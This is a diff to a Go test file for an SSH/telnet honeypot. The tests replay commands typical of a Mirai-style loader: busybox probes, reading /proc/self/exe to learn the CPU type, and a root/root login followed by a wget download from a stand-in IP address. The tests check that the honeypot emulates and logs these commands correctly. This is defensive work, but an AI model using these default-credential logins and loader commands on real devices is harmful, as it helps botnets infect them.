@@ -19,6 +19,7 @@ import (
 	"github.com/the-it-dept/honeypot/internal/shell"
 	"github.com/the-it-dept/honeypot/internal/svc"
 	"github.com/the-it-dept/honeypot/internal/testkit"
+	"github.com/the-it-dept/honeypot/internal/testkit/raced"
 )
 
 type client struct {
@@ -128,6 +129,10 @@ func TestMirai(t *testing.T) {
 	ask("cd /tmp; cat .s || cp /bin/echo .s; /bin/busybox ECCHI", "cat: can't open '.s': No such file or directory\r\n")
 	ask("dd bs=52 count=1 if=.s || cat .s; /bin/busybox ECCHI", "\x7fELF\x01\x01\x01")
 	ask("sh -c 'uname -r'", "4.14.180\r\n")
+	for _, l := range []string{"/bin/busybox cat /proc/self/exe", "cat /proc/self/exe", "cat /proc/$$/exe", "dd if=/proc/self/exe bs=52 count=1", "head -c 52 /proc/self/exe"} { // the loader reads what kind of CPU this is
+		ask(l+" | hexdump -C | head -1; /bin/busybox ECCHI", "7f 45 4c 46 01 01 01")
+	}
+	ask("ls -l /proc/$$/exe", "-> /bin/busybox")
 	ask("/bin/busybox uname -m; /bin/busybox | head -1", "armv7l\r\nBusyBox v1.30.1 (2020-05-16 18:32:20 UTC) multi-call binary.\r\n")
 	ask("uname -m; cat /proc/cpuinfo", "armv7l")
 	ask(`echo -ne "\x7f\x45\x4c\x46\x01\x01" > dvrHelper; /bin/busybox ECCHI`, "applet not found")
@@ -309,4 +314,30 @@ func FuzzDecoder(f *testing.F) {
 			t.Errorf("a terminal of %d by %d", c, r)
 		}
 	})
+}
+
+func TestTheShellGoesOnWithoutItsClient(t *testing.T) {
+	for _, persona := range []string{"linux", "router"} {
+		t.Run(persona, func(t *testing.T) {
+			t.Parallel()
+			c := start(t, map[string]string{"persona": persona})
+			c.until("login: ")
+			c.say("root\r\n")
+			c.until("Password: ")
+			c.say("root\r\nsleep 4\r\necho x > /tmp/last\r\nexit\r\nwget http://203.0.113.9/late\r\n")
+			time.Sleep(300 * time.Millisecond)
+			_ = c.Close()
+			var ran, not bool
+			for end := time.Now().Add(raced.Limit(15 * time.Second)); time.Now().Before(end) && !not; time.Sleep(20 * time.Millisecond) {
+				for _, e := range c.log.Events(event.Command) {
+					ran = ran || strings.Contains(e.Command, "/tmp/last")
+					not = not || strings.Contains(e.Command, "late") && e.Data["ran"] == false
+				}
+			}
+			c.end()
+			if !ran || !not {
+				t.Errorf("ran %v, recorded what was not %v", ran, not)
+			}
+		})
+	}
 }
